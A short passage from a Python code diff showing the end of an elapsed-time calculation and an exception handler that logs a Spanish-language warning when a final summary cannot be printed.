+                              time.monotonic() - _t0)
         except Exception as _e:
             warn(f"no pude imprimir el resumen final: {_e}")
 
